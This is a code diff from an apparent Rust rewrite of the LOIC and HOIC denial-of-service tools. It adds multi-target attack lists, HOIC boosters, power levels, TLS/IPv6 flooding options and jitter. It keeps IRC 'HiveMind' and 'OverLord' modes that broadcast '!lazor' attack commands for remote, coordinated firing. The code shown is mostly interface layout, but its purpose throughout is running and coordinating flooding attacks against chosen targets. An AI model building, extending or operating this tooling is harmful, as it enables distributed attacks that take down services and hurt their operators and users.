-    app.target_ip = ip;
-    app.target_host = host;
 }
 
 fn start_hive(app: &mut App) {
@@ -1054,7 +1429,9 @@ fn stop_hive(app: &mut App) {
     w::set_window_text(ctrl(app, ID_IRC_STATUS), "Disconnected.");
 }
 
-fn reset_defaults(app: &App) {
+fn reset_defaults(app: &mut App) {
+    app.targets.clear();
+    refresh_target_list(app);
     w::set_window_text(ctrl(app, ID_IP), "");
     w::set_window_text(ctrl(app, ID_URL), "");
     w::set_window_text(ctrl(app, ID_TIMEOUT), "30");
@@ -1062,7 +1439,8 @@ fn reset_defaults(app: &App) {
     w::set_window_text(ctrl(app, ID_DATA), "U dun goofed");
     w::set_window_text(ctrl(app, ID_PORT), "80");
     w::combo_set_selection(ctrl(app, ID_METHOD), 0);
-    update_controls_for_method(app, 0);
+    w::combo_set_selection(ctrl(app, ID_POWER), 0);
+    w::combo_set_selection(ctrl(app, ID_BOOSTER), 0);
     w::set_window_text(ctrl(app, ID_THREADS), "10");
     w::set_checked(ctrl(app, ID_WAIT), true);
     w::set_checked(ctrl(app, ID_RANDOM), false);
@@ -1071,6 +1449,11 @@ fn reset_defaults(app: &App) {
     w::set_window_text(ctrl(app, ID_SLSP), "25");
     w::set_checked(ctrl(app, ID_USEGZIP), false);
     w::set_checked(ctrl(app, ID_USEGET), false);
+    w::set_checked(ctrl(app, ID_TLS), false);
+    w::set_checked(ctrl(app, ID_IPV6), false);
+    w::set_window_text(ctrl(app, ID_RATE_LIMIT), "0");
+    w::set_window_text(ctrl(app, ID_JITTER), "0");
+    update_controls_for_method(app, 0);
 }
 
 /// Applies one key=value parameter. Returns true when a visible control changed.
@@ -1208,22 +1591,22 @@ fn apply_param(app: &mut App, key: &str, value: &str) -> bool {
 }
 
 fn stop_attack_silent(app: &mut App) {
-    if let Some(mut a) = app.attack.take() {
-        a.stop();
-        w::set_window_text(ctrl(app, ID_ATTACK), ATTACK_TEXT);
-        lock_controls(app, false);
+    if app.firing {
+        stop_attack(app);
     }
 }
 
 fn start_attack_silent(app: &mut App) {
-    match read_config(app) {
-        Err(_) => {}
-        Ok(cfg) => {
-            w::set_window_text(ctrl(app, ID_ATTACK), STOP_TEXT);
-            lock_controls(app, true);
-            app.attack = Some(AttackController::start(cfg));
+    if app.firing {
+        return;
+    }
+    if app.targets.is_empty() {
+        if let Ok(row) = row_from_fields(app) {
+            app.targets.push(row);
+            refresh_target_list(app);
         }
     }
+    let _ = start_attack(app);
 }
 
 fn process_hive_command(app: &mut App, text: &str) {
@@ -1379,12 +1762,33 @@ fn stop_overlord(app: &mut App) {
     }
 }
 
+fn format_output(bytes: u64) -> String {
+    if bytes < 1024 {
+        format!("{} bytes", bytes)
+    } else if bytes < 1024 * 1024 {
+        format!("{:.4} kb", bytes as f64 / 1024.0)
+    } else if bytes < 1024 * 1024 * 1024 {
+        format!("{:.4} mb", bytes as f64 / (1024.0 * 1024.0))
+    } else {
+        format!("{:.4} gb", bytes as f64 / (1024.0 * 1024.0 * 1024.0))
+    }
+}
+
 fn on_tick(app: &mut App) {
-    // Update stats from flooders.
-    let snap = match &app.attack {
-        Some(a) => a.snapshot(),
-        None => Snapshot::default(),
-    };
+    // Aggregate stats from every running engine (LOIC workers + HOIC boosters).
+    let mut snap = Snapshot::default();
+    for a in &app.attacks {
+        let s = a.snapshot();
+        snap.idle += s.idle;
+        snap.connecting += s.connecting;
+        snap.requesting += s.requesting;
+        snap.downloading += s.downloading;
+        snap.requested += s.requested;
+        snap.downloaded += s.downloaded;
+        snap.failed += s.failed;
+        snap.bytes_sent += s.bytes_sent;
+        snap.bytes_received += s.bytes_received;
+    }
     app.last_stats = snap.clone();
     w::set_window_text(ctrl(app, ID_STAT_IDLE), &snap.idle.to_string());
     w::set_window_text(ctrl(app, ID_STAT_CONNECTING), &snap.connecting.to_string());
@@ -1393,6 +1797,15 @@ fn on_tick(app: &mut App) {
     w::set_window_text(ctrl(app, ID_STAT_REQUESTED), &snap.requested.to_string());
     w::set_window_text(ctrl(app, ID_STAT_DOWNLOADED), &snap.downloaded.to_string());
     w::set_window_text(ctrl(app, ID_STAT_FAILED), &snap.failed.to_string());
+    let output = snap.bytes_sent + app.hoic_total.load(Ordering::Relaxed);
+    w::set_window_text(ctrl(app, ID_OUTPUT_VALUE), &format_output(output));
+    let status_text = if app.firing { "ENGAGING TARGETS" } else { "STANDING BY" };
+    if w::window_text(ctrl(app, ID_BATTLE_STATUS)) != status_text {
+        w::set_window_text(ctrl(app, ID_BATTLE_STATUS), status_text);
+        unsafe {
+            w::InvalidateRect(ctrl(app, ID_BATTLE_STATUS), std::ptr::null(), 1);
+        }
+    }
 
     // IRC events.
     let mut events = Vec::new();
@@ -1756,9 +2169,8 @@ fn open_ezgrab(app: &mut App) {
         hIconSm: 0,
     };
     unsafe { w::RegisterClassExW(&wc) };
-    let method = METHODS.get(method_index(app)).copied().unwrap_or("TCP");
+    let method = method_hive_name(method_index(app));
     let ip = w::window_text(ctrl(app, ID_IP));
-    let target = w::window_text(ctrl(app, ID_TARGET));
     let url = w::window_text(ctrl(app, ID_URL));
     let hivemind = format!(
         "!lazor targetip={} targethost={}default timeout={} subsite={} message={} port={} method={} threads={} wait={} random={} speed={} sockspthread={} useget={} usegzip={} start",
@@ -1771,14 +2183,13 @@ fn open_ezgrab(app: &mut App) {
         method,
         w::window_text(ctrl(app, ID_THREADS)),
         w::is_checked(ctrl(app, ID_WAIT)),
-        (w::is_checked(ctrl(app, ID_RANDOM)) && method_index(app) >= 2)
-            || (w::is_checked(ctrl(app, ID_MSGRANDOM)) && method_index(app) < 2),
+        (w::is_checked(ctrl(app, ID_RANDOM)) && matches!(method_index(app), 2 | 4 | 5))
+            || (w::is_checked(ctrl(app, ID_MSGRANDOM)) && matches!(method_index(app), 0 | 1 | 6)),
         w::trackbar_pos(ctrl(app, ID_SPEED)),
         w::window_text(ctrl(app, ID_SLSP)),
         w::is_checked(ctrl(app, ID_USEGET)),
         w::is_checked(ctrl(app, ID_USEGZIP)),
     );
-    let _ = target;
     let overlord = format!(
         "http://hive.mind/go?@targetip={}@&@targethost={}@&@timeout={}@&@subsite={}@&@message={}@&@port={}@&@method={}@&@threads={}@&@wait={}@&@random={}@&@speed={}@&@sockspthread={}@&@useget={}@&@usegzip={}@",
         ip,
@@ -1790,8 +2201,8 @@ fn open_ezgrab(app: &mut App) {
         method,
         w::window_text(ctrl(app, ID_THREADS)),
         w::is_checked(ctrl(app, ID_WAIT)),
-        (w::is_checked(ctrl(app, ID_RANDOM)) && method_index(app) >= 2)
-            || (w::is_checked(ctrl(app, ID_MSGRANDOM)) && method_index(app) < 2),
+        (w::is_checked(ctrl(app, ID_RANDOM)) && matches!(method_index(app), 2 | 4 | 5))
+            || (w::is_checked(ctrl(app, ID_MSGRANDOM)) && matches!(method_index(app), 0 | 1 | 6)),
         w::trackbar_pos(ctrl(app, ID_SPEED)),
         w::window_text(ctrl(app, ID_SLSP)),
         w::is_checked(ctrl(app, ID_USEGET)),
@@ -1897,94 +2308,130 @@ fn build_ui(app: &mut App, inst: isize) {
     let f = app.font_label;
     let main = app.hwnd;
 
-    // Banner + github label are painted by the main window itself.
     // Group boxes.
-    let gb1 = b.group(main, "1. Select your target", 0, 0, 212, 65, 488, 75);
-    let gb2 = b.group(main, "Selected target", 0, 0, 212, 148, 758, 103);
-    let gb3 = b.group(main, "2. Attack options", 0, 0, 212, 263, 757, 130);
-    let gb4 = b.group(main, "3. Ready?", 0, 0, 712, 65, 258, 75);
-    let gb5 = b.group(main, "Attack status", 0, 0, 212, 406, 758, 68);
+    let gb1 = b.group(main, "1. Targets", 0, 0, 212, 62, 844, 212);
+    let gb2 = b.group(main, "2. Attack options", 0, 0, 212, 280, 844, 190);
+    let gb3 = b.group(main, "3. Ready?", 0, 0, 212, 476, 280, 88);
+    let gb4 = b.group(main, "Output", 0, 0, 500, 476, 556, 88);
+    let gb5 = b.group(main, "Attack status", 0, 0, 212, 570, 844, 76);
     for g in [gb1, gb2, gb3, gb4, gb5] {
         unsafe { w::SetWindowLongPtrW(g, w::GWLP_USERDATA, app as *mut App as isize) };
     }
 
-    // Top-level radio buttons and IRC / Overlord controls.
+    // Top strip: HiveMind / OverLord.
     let r_manual = b.add(
-        main, "BUTTON", "Manual Mode (Do it yourself)",
-        w::BS_AUTORADIOBUTTON | w::WS_TABSTOP | w::WS_GROUP, ID_HIVE_OFF, 212, 15, 163, 18, f,
+        main, "BUTTON", "Manual Mode",
+        w::BS_AUTORADIOBUTTON | w::WS_TABSTOP | w::WS_GROUP, ID_HIVE_OFF, 212, 12, 104, 18, f,
     );
     w::set_checked(r_manual, true);
     let _ = b.add(
-        main, "BUTTON", "IRC Mode (HiveMind)",
-        w::BS_AUTORADIOBUTTON | w::WS_TABSTOP, ID_HIVE_ON, 377, 15, 124, 18, f,
+        main, "BUTTON", "IRC (HiveMind)",
+        w::BS_AUTORADIOBUTTON | w::WS_TABSTOP, ID_HIVE_ON, 320, 12, 124, 18, f,
     );
     let _ = b.add(
         main, "BUTTON", "DAMN OverLord",
-        w::BS_AUTORADIOBUTTON | w::WS_TABSTOP, ID_OL_ON, 377, 39, 104, 18, f,
+        w::BS_AUTORADIOBUTTON | w::WS_TABSTOP, ID_OL_ON, 320, 34, 124, 18, f,
     );
-    let _ = b.add(main, "STATIC", "IRC server", w::SS_LEFT, 0, 502, 1, 58, 14, f);
-    let _ = b.add(main, "EDIT", "", w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_HIVE_SERVER, 505, 15, 107, 20, f);
-    let _ = b.add(main, "STATIC", "Port", w::SS_LEFT, 0, 615, 1, 26, 14, f);
-    let _ = b.add(main, "EDIT", "6667", w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_HIVE_PORT, 618, 15, 53, 20, f);
-    let _ = b.add(main, "STATIC", "Channel", w::SS_LEFT, 0, 674, 1, 46, 14, f);
-    let _ = b.add(main, "EDIT", "#loic", w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_HIVE_CHANNEL, 677, 15, 77, 20, f);
-    let _ = b.add(main, "STATIC", "Disconnected.", w::SS_LEFT, ID_IRC_STATUS, 760, 17, 210, 16, f);
-    let _ = b.add(main, "EDIT", "", w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_OL_URL, 505, 39, 107, 20, f);
-    let _ = b.add(main, "STATIC", "Interval:", w::SS_LEFT, 0, 680, 43, 45, 14, f);
-    let _ = b.add(main, "EDIT", "30", w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_OL_TIME, 727, 39, 27, 20, f);
-    let _ = b.add(main, "STATIC", "Disconnected.", w::SS_LEFT, ID_OL_STATUS, 760, 43, 210, 16, f);
+    let _ = b.add(main, "STATIC", "IRC server", w::SS_LEFT, 0, 502, 1, 58, 16, f);
+    let _ = b.add(main, "EDIT", "", w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_HIVE_SERVER, 505, 14, 107, 22, f);
+    let _ = b.add(main, "STATIC", "Port", w::SS_LEFT, 0, 615, 1, 26, 16, f);
+    let _ = b.add(main, "EDIT", "6667", w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_HIVE_PORT, 618, 14, 53, 22, f);
+    let _ = b.add(main, "STATIC", "Channel", w::SS_LEFT, 0, 674, 1, 46, 16, f);
+    let _ = b.add(main, "EDIT", "#loic", w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_HIVE_CHANNEL, 677, 14, 77, 22, f);
+    let _ = b.add(main, "STATIC", "Disconnected.", w::SS_LEFT, ID_IRC_STATUS, 760, 17, 190, 16, f);
+    let _ = b.add(main, "STATIC", "OL URL", w::SS_LEFT, 0, 450, 41, 48, 16, f);
+    let _ = b.add(main, "EDIT", "", w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_OL_URL, 505, 38, 107, 22, f);
+    let _ = b.add(main, "STATIC", "Interval:", w::SS_LEFT, 0, 680, 42, 45, 16, f);
+    let _ = b.add(main, "EDIT", "30", w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_OL_TIME, 727, 38, 27, 22, f);
+    let _ = b.add(main, "STATIC", "Disconnected.", w::SS_LEFT, ID_OL_STATUS, 760, 41, 190, 16, f);
     let up = b.add(
-        main, "BUTTON", "Up?", w::BS_AUTOCHECKBOX | w::WS_TABSTOP, ID_OL_UP, 626, 40, 45, 18, f,
+        main, "BUTTON", "Up?", w::BS_AUTOCHECKBOX | w::WS_TABSTOP, ID_OL_UP, 626, 39, 45, 18, f,
     );
     w::set_checked(up, true);
 
-    // Group 1: select your target.
-    let _ = b.add(gb1, "STATIC", "URL", w::SS_RIGHT, 0, 3, 23, 30, 14, f);
-    let _ = b.add(gb1, "EDIT", "", w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_URL, 39, 20, 365, 20, f);
-    let _ = b.add(gb1, "BUTTON", "Lock on", w::BS_OWNERDRAW | w::WS_TABSTOP, ID_LOCK_URL, 410, 19, 71, 22, f);
-    let _ = b.add(gb1, "STATIC", "IP", w::SS_RIGHT, 0, 3, 50, 30, 14, f);
-    let _ = b.add(gb1, "EDIT", "", w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_IP, 39, 48, 365, 20, f);
-    let _ = b.add(gb1, "BUTTON", "Lock on", w::BS_OWNERDRAW | w::WS_TABSTOP, ID_LOCK_IP, 410, 46, 71, 22, f);
-
-    // Group 2: selected target.
-    let _ = b.add(
-        gb2, "EDIT", "N O N E !",
-        w::ES_CENTER | w::ES_READONLY, ID_TARGET, 6, 19, 746, 76, app.font_target,
-    );
-
-    // Group 3: attack options.
-    let _ = b.add(gb3, "STATIC", "Timeout", w::SS_CENTER, 0, 6, 23, 50, 15, f);
-    let _ = b.add(gb3, "EDIT", "30", w::ES_CENTER | w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_TIMEOUT, 6, 41, 50, 20, f);
-    let _ = b.add(gb3, "STATIC", "HTTP Subsite", w::SS_CENTER, 0, 62, 21, 77, 17, f);
-    let _ = b.add(gb3, "EDIT", "/", w::ES_CENTER | w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_SUBSITE, 63, 41, 259, 20, f);
-    let _ = b.add(gb3, "BUTTON", "Append random chars to the URL", w::BS_AUTOCHECKBOX | w::WS_TABSTOP, ID_RANDOM, 138, 21, 187, 18, f);
-    let _ = b.add(gb3, "STATIC", "TCP / UDP message", w::SS_CENTER, 0, 329, 21, 105, 16, f);
-    let _ = b.add(gb3, "EDIT", "U dun goofed", w::ES_CENTER | w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_DATA, 330, 41, 312, 20, f);
-    let _ = b.add(gb3, "BUTTON", "Append random chars to the message", w::BS_AUTOCHECKBOX | w::WS_TABSTOP, ID_MSGRANDOM, 437, 21, 212, 18, f);
-    let _ = b.add(gb3, "BUTTON", "use GET", w::BS_AUTOCHECKBOX | w::WS_TABSTOP, ID_USEGET, 657, 23, 67, 18, f);
-    let _ = b.add(gb3, "BUTTON", "use gZip", w::BS_AUTOCHECKBOX | w::WS_TABSTOP, ID_USEGZIP, 657, 44, 68, 18, f);
-    let _ = b.add(gb3, "STATIC", "", w::SS_CENTERIMAGE, ID_SEP_OPTIONS, 6, 68, 746, 1, f);
-    let _ = b.add(gb3, "EDIT", "80", w::ES_CENTER | w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_PORT, 6, 77, 60, 20, f);
-    let _ = b.add(gb3, "STATIC", "Port", w::SS_CENTER, 0, 6, 101, 60, 15, f);
-    let combo = b.add(
-        gb3, "COMBOBOX", "",
-        w::CBS_DROPDOWNLIST | w::CBS_OWNERDRAWFIXED | w::CBS_HASSTRINGS | w::WS_TABSTOP | w::WS_VSCROLL,
-        ID_METHOD, 75, 76, 75, 22, f,
-    );
+    // Group 1: targets.
+    let _ = b.add(gb1, "STATIC", "URL", w::SS_RIGHT, 0, 6, 20, 30, 16, f);
+    let _ = b.add(gb1, "EDIT", "", w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_URL, 40, 17, 250, 22, f);
+    let _ = b.add(gb1, "STATIC", "IP", w::SS_RIGHT, 0, 294, 20, 18, 16, f);
+    let _ = b.add(gb1, "EDIT", "", w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_IP, 316, 17, 138, 22, f);
+    let _ = b.add(gb1, "STATIC", "Port", w::SS_RIGHT, 0, 458, 20, 32, 16, f);
+    let _ = b.add(gb1, "EDIT", "80", w::ES_CENTER | w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_PORT, 494, 17, 48, 22, f);
+    let _ = b.add(gb1, "STATIC", "Method", w::SS_RIGHT, 0, 546, 20, 48, 16, f);
+    let combo_style = w::CBS_DROPDOWNLIST
+        | w::CBS_OWNERDRAWFIXED
+        | w::CBS_HASSTRINGS
+        | w::WS_TABSTOP
+        | w::WS_VSCROLL;
+    // For a CBS_DROPDOWNLIST the CreateWindow height is the full dropped
+    // height (closed height + list), so size each combo to fit its items.
+    let method_combo = b.add(gb1, "COMBOBOX", "", combo_style, ID_METHOD, 598, 16, 128, 26 + 7 * 22, f);
     for m in METHODS {
-        w::combo_add_string(combo, m);
+        w::combo_add_string(method_combo, m);
     }
-    w::combo_set_selection(combo, 0);
-    let _ = b.add(gb3, "STATIC", "Method", w::SS_CENTER, 0, 75, 101, 75, 15, f);
-    let _ = b.add(gb3, "EDIT", "10", w::ES_CENTER | w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_THREADS, 161, 77, 57, 20, f);
-    let _ = b.add(gb3, "STATIC", "Threads", w::SS_CENTER, 0, 161, 101, 57, 15, f);
-    let _ = b.add(gb3, "BUTTON", "Wait for reply", w::BS_AUTOCHECKBOX | w::WS_TABSTOP, ID_WAIT, 231, 79, 91, 18, f);
-    let _ = b.add(gb3, "EDIT", "25", w::ES_CENTER | w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_SLSP, 343, 77, 57, 20, f);
-    let _ = b.add(gb3, "STATIC", "Sockets / Thread", w::SS_CENTER, 0, 327, 102, 92, 15, f);
+    w::combo_set_selection(method_combo, 0);
+
+    let _ = b.add(gb1, "STATIC", "Power", w::SS_RIGHT, 0, 6, 48, 42, 16, f);
+    let power_combo = b.add(gb1, "COMBOBOX", "", combo_style, ID_POWER, 50, 44, 86, 26 + 3 * 22, f);
+    for p in POWERS {
+        w::combo_add_string(power_combo, p);
+    }
+    w::combo_set_selection(power_combo, 0);
+    let _ = b.add(gb1, "STATIC", "Booster", w::SS_RIGHT, 0, 140, 48, 50, 16, f);
+    let boosters = discover_boosters();
+    let booster_h = 26 + 22 * boosters.len().max(1) as i32;
+    let booster_combo = b.add(gb1, "COMBOBOX", "", combo_style, ID_BOOSTER, 192, 44, 162, booster_h, f);
+    for name in &boosters {
+        w::combo_add_string(booster_combo, name);
+    }
+    let generic = boosters
+        .iter()
+        .position(|n| n.eq_ignore_ascii_case("GenericBoost.hoic"))
+        .unwrap_or(0);
+    w::combo_set_selection(booster_combo, generic);
+    // Owner-draw fixed combos default to zero item height; set both the
+    // closed selection height and the dropdown list item height explicitly.
+    for c in [method_combo, power_combo, booster_combo] {
+        unsafe {
+            w::SendMessageW(c, w::CB_SETITEMHEIGHT, 0, 22);
+            w::SendMessageW(c, w::CB_SETITEMHEIGHT, usize::MAX, 20);
+        }
+    }
+    let _ = b.add(gb1, "BUTTON", "Add target", w::BS_OWNERDRAW | w::WS_TABSTOP, ID_ADD_TARGET, 362, 43, 92, 26, f);
+    let _ = b.add(gb1, "BUTTON", "Remove", w::BS_OWNERDRAW | w::WS_TABSTOP, ID_REM_TARGET, 460, 43, 74, 26, f);
+    let _ = b.add(gb1, "BUTTON", "Clear", w::BS_OWNERDRAW | w::WS_TABSTOP, ID_CLEAR_TARGETS, 540, 43, 64, 26, f);
+    let _ = b.add(gb1, "STATIC", "Attack fires every row below.", w::SS_LEFT, ID_HINT, 612, 49, 224, 16, f);
+    let list_style = w::WS_VSCROLL
+        | w::WS_BORDER
+        | w::WS_TABSTOP
+        | w::LBS_NOTIFY
+        | w::LBS_NOINTEGRALHEIGHT;
+    let _ = b.add(gb1, "LISTBOX", "", list_style, ID_TARGET_LIST, 6, 78, 832, 126, app.font_list);
+
+    // Group 2: attack options.
+    let _ = b.add(gb2, "STATIC", "Timeout", w::SS_CENTER, 0, 6, 16, 50, 16, f);
+    let _ = b.add(gb2, "EDIT", "30", w::ES_CENTER | w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_TIMEOUT, 6, 34, 50, 22, f);
+    let _ = b.add(gb2, "STATIC", "HTTP Subsite", w::SS_CENTER, 0, 62, 16, 110, 16, f);
+    let _ = b.add(gb2, "EDIT", "/", w::ES_CENTER | w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_SUBSITE, 62, 34, 250, 22, f);
+    let _ = b.add(gb2, "BUTTON", "Append random chars to the URL", w::BS_AUTOCHECKBOX | w::WS_TABSTOP, ID_RANDOM, 326, 36, 212, 18, f);
+    let _ = b.add(gb2, "STATIC", "TCP / UDP message", w::SS_CENTER, 0, 548, 16, 200, 16, f);
+    let _ = b.add(gb2, "EDIT", "U dun goofed", w::ES_CENTER | w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_DATA, 548, 34, 286, 22, f);
+
+    let _ = b.add(gb2, "STATIC", "Threads", w::SS_CENTER, 0, 6, 62, 60, 16, f);
+    let _ = b.add(gb2, "EDIT", "10", w::ES_CENTER | w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_THREADS, 6, 80, 60, 22, f);
+    let _ = b.add(gb2, "STATIC", "Sockets / Thread", w::SS_CENTER, 0, 74, 62, 96, 16, f);
+    let _ = b.add(gb2, "EDIT", "25", w::ES_CENTER | w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_SLSP, 80, 80, 60, 22, f);
+    let wait = b.add(gb2, "BUTTON", "Wait for reply", w::BS_AUTOCHECKBOX | w::WS_TABSTOP, ID_WAIT, 150, 82, 112, 18, f);
+    w::set_checked(wait, true);
+    let _ = b.add(gb2, "BUTTON", "Append random chars to the message", w::BS_AUTOCHECKBOX | w::WS_TABSTOP, ID_MSGRANDOM, 274, 82, 232, 18, f);
+    let _ = b.add(gb2, "BUTTON", "use GET", w::BS_AUTOCHECKBOX | w::WS_TABSTOP, ID_USEGET, 516, 66, 76, 18, f);
+    let _ = b.add(gb2, "BUTTON", "use gZip", w::BS_AUTOCHECKBOX | w::WS_TABSTOP, ID_USEGZIP, 516, 86, 76, 18, f);
+    let _ = b.add(gb2, "BUTTON", "TLS (HTTPS)", w::BS_AUTOCHECKBOX | w::WS_TABSTOP, ID_TLS, 598, 66, 100, 18, f);
+    let _ = b.add(gb2, "BUTTON", "IPv6", w::BS_AUTOCHECKBOX | w::WS_TABSTOP, ID_IPV6, 598, 86, 64, 18, f);
+
     let speed = b.add(
-        gb3, "msctls_trackbar32", "",
+        gb2, "msctls_trackbar32", "",
         w::TBS_HORZ | w::TBS_AUTOTICKS | w::WS_TABSTOP | w::WS_CLIPSIBLINGS,
-        ID_SPEED, 414, 72, 338, 45, 0,
+        ID_SPEED, 6, 112, 420, 34, 0,
     );
     unsafe {
         w::SendMessageW(speed, w::TBM_SETRANGEMIN, 0, 0);
@@ -1992,56 +2439,71 @@ fn build_ui(app: &mut App, inst: isize) {
         w::SendMessageW(speed, w::TBM_SETTICFREQ, 1, 0);
         w::SendMessageW(speed, w::TBM_SETPOS, 1, 0);
     }
-    // Transparent custom speed label so the full text paints over the trackbar.
-    let label_class = w::wide("LOIC_LABEL");
-    let label_text = w::wide("<= faster     Speed     slower =>");
-    let speed_label = b.add_ex(
-        gb3, "LOIC_LABEL", "<= faster     Speed     slower =>",
-        0, w::WS_EX_TRANSPARENT, ID_SPEED_LABEL, 362, 101, 390, 15, f,
+    let _ = b.add_ex(
+        gb2, "LOIC_LABEL", "<= faster     Speed     slower =>",
+        0, w::WS_EX_TRANSPARENT, ID_SPEED_LABEL, 6, 146, 420, 16, f,
     );
-    let _ = (label_class, label_text, speed_label);
     unsafe {
         let sl = *b.controls.get(&ID_SPEED_LABEL).unwrap();
         w::SetWindowLongPtrW(sl, w::GWLP_USERDATA, app as *mut App as isize);
         w::SetWindowPos(sl, w::HWND_TOP, 0, 0, 0, 0, w::SWP_NOMOVE | w::SWP_NOSIZE | w::SWP_NOACTIVATE);
     }
+    let _ = b.add(gb2, "STATIC", "Rate limit", w::SS_CENTER, 0, 436, 112, 70, 16, f);
+    let _ = b.add(gb2, "EDIT", "0", w::ES_CENTER | w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_RATE_LIMIT, 436, 130, 64, 22, f);
+    let _ = b.add(gb2, "STATIC", "Jitter (ms)", w::SS_CENTER, 0, 508, 112, 70, 16, f);
+    let _ = b.add(gb2, "EDIT", "0", w::ES_CENTER | w::ES_AUTOHSCROLL | w::WS_TABSTOP, ID_JITTER, 508, 130, 64, 22, f);
+    let _ = b.add(
+        gb2, "STATIC",
+        "Power = 1 / 2 / 4 sockets per HTTP worker.\r\nBooster applies to HTTP + Booster rows.",
+        w::SS_LEFT, 0, 586, 122, 250, 34, f,
+    );
 
-    // Group 4: attack button.
-    let _ = b.add(gb4, "BUTTON", ATTACK_TEXT, w::BS_OWNERDRAW | w::WS_TABSTOP, ID_ATTACK, 6, 19, 246, 50, app.font_attack);
+    // Group 3: attack button.
+    let _ = b.add(gb3, "BUTTON", ATTACK_TEXT, w::BS_OWNERDRAW | w::WS_TABSTOP, ID_ATTACK, 6, 18, 268, 56, app.font_attack);
+
+    // Group 4: output / battle status.
+    let _ = b.add(gb4, "STATIC", "TOTAL OUTPUT", w::SS_LEFT, 0, 14, 14, 140, 16, f);
+    let _ = b.add(gb4, "STATIC", "0 bytes", w::SS_LEFT, ID_OUTPUT_VALUE, 14, 32, 300, 42, app.font_output);
+    let _ = b.add(gb4, "STATIC", "STANDING BY", w::SS_RIGHT | w::SS_CENTERIMAGE, ID_BATTLE_STATUS, 330, 32, 212, 34, app.font_status);
 
     // Group 5: attack status.
     let stats = [
-        (ID_STAT_IDLE, "Idle", 6),
-        (ID_STAT_CONNECTING, "Connecting", 113),
-        (ID_STAT_REQUESTING, "Requesting", 220),
-        (ID_STAT_DOWNLOADING, "Downloading", 327),
-        (ID_STAT_DOWNLOADED, "Downloaded", 434),
-        (ID_STAT_REQUESTED, "Requested", 541),
-        (ID_STAT_FAILED, "Failed", 648),
+        (ID_STAT_IDLE, "Idle"),
+        (ID_STAT_CONNECTING, "Connecting"),
+        (ID_STAT_REQUESTING, "Requesting"),
+        (ID_STAT_DOWNLOADING, "Downloading"),
+        (ID_STAT_DOWNLOADED, "Downloaded"),
+        (ID_STAT_REQUESTED, "Requested"),
+        (ID_STAT_FAILED, "Failed"),
     ];
-    for &(id, label, x) in &stats {
-        let _ = b.add(gb5, "STATIC", label, w::SS_CENTER | w::SS_CENTERIMAGE, 0, x, 16, 101, 24, f);
-        let _ = id;
+    for (i, &(_id, label)) in stats.iter().enumerate() {
+        let x = 6 + i as i32 * 118;
+        let _ = b.add(gb5, "STATIC", label, w::SS_CENTER | w::SS_CENTERIMAGE, 0, x, 16, 118, 24, f);
     }
-    let _ = b.add(gb5, "STATIC", "", w::SS_CENTERIMAGE, ID_SEP_STATUS, 6, 40, 746, 1, f);
-    for &(id, _label, x) in &stats {
-        let _ = b.add(gb5, "STATIC", "", w::SS_CENTER | w::SS_CENTERIMAGE, id, x, 41, 101, 24, f);
+    let _ = b.add(gb5, "STATIC", "", w::SS_CENTERIMAGE, ID_SEP_STATUS, 6, 40, 832, 1, f);
+    for (i, &(id, _label)) in stats.iter().enumerate() {
+        let x = 6 + i as i32 * 118;
+        let _ = b.add(gb5, "STATIC", "", w::SS_CENTER | w::SS_CENTERIMAGE, id, x, 41, 118, 24, f);
     }
 
     app.controls = b.controls;
     update_controls_for_method(app, 0);
+    refresh_target_list(app);
 }
 
-/// Owns the LOIC main window and its GDI resources for the unified shell.
-pub struct LoicWindow {
-    pub hwnd: isize,
+struct MainWindow {
+    hwnd: isize,
     app: Box<App>,
 }
 
-impl Drop for LoicWindow {
+impl Drop for MainWindow {
     fn drop(&mut self) {
-        if let Some(mut a) = self.app.attack.take() {
+        for a in self.app.attacks.drain(..) {
+            let mut a = a;
             a.stop();
+        }
+        if let Some(mut h) = self.app.hoic_attack.take() {
+            h.stop();
         }
         if let Some(h) = self.app.irc.take() {
             h.stop.store(true, Ordering::Relaxed);
@@ -2052,6 +2514,7 @@ impl Drop for LoicWindow {
             for h in [
                 self.app.bg_brush,
                 self.app.edit_brush,
+                self.app.list_brush,
                 self.app.btn_brush,
                 self.app.azure_brush,
                 self.app.blue_brush,
@@ -2061,7 +2524,9 @@ impl Drop for LoicWindow {
                 self.app.black_brush,
                 self.app.font_label,
                 self.app.font_attack,
-                self.app.font_target,
+                self.app.font_list,
+                self.app.font_output,
+                self.app.font_status,
             ] {
                 w::DeleteObject(h);
             }
@@ -2069,16 +2534,9 @@ impl Drop for LoicWindow {
     }
 }
 
-/// Creates the LOIC window (hidden until the shell activates it).
-pub fn create(
-    hidden: bool,
-    hive: bool,
-    irc_server: &str,
-    irc_port: &str,
-    irc_channel: &str,
-) -> Option<LoicWindow> {
+pub fn run(hidden: bool, hive: bool, irc_server: &str, irc_port: &str, irc_channel: &str) {
     if !ensure_eula(hidden) {
-        return None;
+        return;
     }
     unsafe {
         let icc = w::INITCOMMONCONTROLSEX {
@@ -2088,12 +2546,13 @@ pub fn create(
         w::InitCommonControlsEx(&icc);
     }
     let inst = unsafe { w::GetModuleHandleW(std::ptr::null()) };
-    let class_name = w::wide("LOIC_RS_WINDOW_CLASS");
+    let class_name = w::wide("LOIC_UNIFIED_WINDOW");
